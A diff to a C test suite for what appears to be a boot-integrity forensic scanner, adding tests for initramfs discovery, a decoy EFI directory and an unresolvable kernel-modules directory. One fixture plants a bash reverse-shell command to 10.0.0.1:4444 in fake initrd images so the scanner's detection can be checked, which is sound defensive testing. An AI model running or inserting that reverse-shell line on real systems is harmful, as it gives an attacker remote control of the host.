@@ -671,6 +671,87 @@ static void test_host_profile(void) {
     TEST_PASS("test_host_profile");
 }
 
+static void link_in_root(const char *target, const char *name) {
+    char p[512];
+    snprintf(p, sizeof(p), "%s/%s", g_root, name);
+    ASSERT_INT_EQ(symlink(target, p), 0, "symlink");
+}
+
+/* Boot images Bootle cannot reach, or finds only by an unusual name, are never passed over in silence. */
+static void test_initramfs_not_passed_over(void) {
+    TEST_START("test_initramfs_not_passed_over");
+    static const char EVIL[] = "#!/bin/sh\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n";
+    forensic_scan_report_t *r = calloc(1, sizeof(*r));
+    write_initrd("booster-linux.img", EVIL);
+    ASSERT_INT_EQ(forensic_scan_run(NULL, g_root, NULL, NULL, NULL, NULL, r), BOOTLE_OK, "Scan must run");
+    ASSERT_TRUE(r->initramfs.threats_detected > 0, "booster image audited");
+    rm_boot("booster-linux.img");
+
+    mk("boot/0123456789abcdef0123456789abcdef");
+    mk("boot/0123456789abcdef0123456789abcdef/6.1.0");
+    write_initrd("0123456789abcdef0123456789abcdef/6.1.0/initrd", EVIL);
+    ASSERT_INT_EQ(forensic_scan_run(NULL, g_root, NULL, NULL, NULL, NULL, r), BOOTLE_OK, "Scan must run");
+    ASSERT_TRUE(r->initramfs.threats_detected > 0, "kernel-install image audited");
+    rm_boot("0123456789abcdef0123456789abcdef/6.1.0/initrd");
+
+    mk("boot/initrd-folder");
+    link_in_root("missing", "boot/initrd.img.old");
+    ASSERT_INT_EQ(forensic_scan_run(NULL, g_root, NULL, NULL, NULL, NULL, r), BOOTLE_OK, "Scan must run");
+    ASSERT_INT_EQ(r->status[SCAN_MOD_INITRAMFS], SCAN_STATUS_NA, "A dangling link and a folder are no images");
+    rm_boot("initrd.img.old");
+
+    link_in_root("initrd.img-6.1", "boot/initrd.img-6.1");
+    ASSERT_INT_EQ(forensic_scan_run(NULL, g_root, NULL, NULL, NULL, NULL, r), BOOTLE_OK, "Scan must run");
+    ASSERT_INT_EQ(r->initramfs.images_skipped, 1, "A link loop is an image not audited");
+    rm_boot("initrd.img-6.1");
+    free(r);
+    TEST_PASS("test_initramfs_not_passed_over");
+}
+
+/* EFI files planted in the root's own /boot/efi must not stop the disk's ESP from being read. */
+static void test_decoy_esp_directory(void) {
+    TEST_START("test_decoy_esp_directory");
+    uint8_t pe[0x400], mbr[4096] = {0};
+    size_t len = build_pe(pe, sizeof(pe));
+    char p[256], img[256];
+    snprintf(p, sizeof(p), "%s/boot/efi/EFI/BOOT/BOOTX64.EFI", g_root);
+    snprintf(img, sizeof(img), "%s/disk.img", g_root);
+    mbr[446 + 4] = 0xEF;
+    mbr[510] = 0x55;
+    mbr[511] = 0xAA;
+    FILE *fp = fopen(p, "wb");
+    ASSERT_TRUE(fp && fwrite(pe, 1, len, fp) == len && fclose(fp) == 0, "Write decoy");
+    fp = fopen(img, "wb");
+    ASSERT_TRUE(fp && fwrite(mbr, 1, sizeof(mbr), fp) == sizeof(mbr) && fclose(fp) == 0, "Write disk with an ESP");
+    forensic_scan_report_t *r = calloc(1, sizeof(*r));
+    ASSERT_INT_EQ(forensic_scan_run(img, g_root, NULL, NULL, NULL, NULL, r), BOOTLE_OK, "Scan must run");
+    ASSERT_INT_EQ(r->uefi.efi_files_scanned, 1, "The folder is still scanned");
+    ASSERT_INT_EQ(r->status[SCAN_MOD_UEFI], SCAN_STATUS_ERROR, "The disk's ESP has no node in an image file: not OK");
+    free(r);
+    unlink(p);
+    unlink(img);
+    TEST_PASS("test_decoy_esp_directory");
+}
+
+static void test_unresolvable_modules_dir(void) {
+    TEST_START("test_unresolvable_modules_dir");
+    char root[] = "/tmp/test_bootle_mods_XXXXXX", p[128];
+    ASSERT_TRUE(mkdtemp(root) != NULL, "mkdtemp");
+    snprintf(p, sizeof(p), "%s/lib", root);
+    ASSERT_INT_EQ(mkdir(p, 0755), 0, "lib");
+    snprintf(p, sizeof(p), "%s/lib/modules", root);
+    ASSERT_INT_EQ(symlink("modules", p), 0, "link loop");
+    forensic_scan_report_t *r = calloc(1, sizeof(*r));
+    ASSERT_INT_EQ(forensic_scan_run(NULL, root, NULL, NULL, NULL, NULL, r), BOOTLE_OK, "Scan must run");
+    ASSERT_INT_EQ(r->status[SCAN_MOD_KERNEL], SCAN_STATUS_ERROR, "Modules nobody could list: not OK");
+    free(r);
+    unlink(p);
+    snprintf(p, sizeof(p), "%s/lib", root);
+    rmdir(p);
+    rmdir(root);
+    TEST_PASS("test_unresolvable_modules_dir");
+}
+
 int main(void) {
     printf("\n--- Running Forensic Scan Orchestrator Tests ---\n");
     if (!mkdtemp(g_root)) {
@@ -695,6 +776,9 @@ int main(void) {
     test_quarantine_export();
     test_initramfs_discovery();
     test_initramfs_symlink_escape();
+    test_initramfs_not_passed_over();
+    test_decoy_esp_directory();
+    test_unresolvable_modules_dir();
     test_btrfs_subvol_root_descent();
     test_target_os_linux();
     test_target_os_windows();
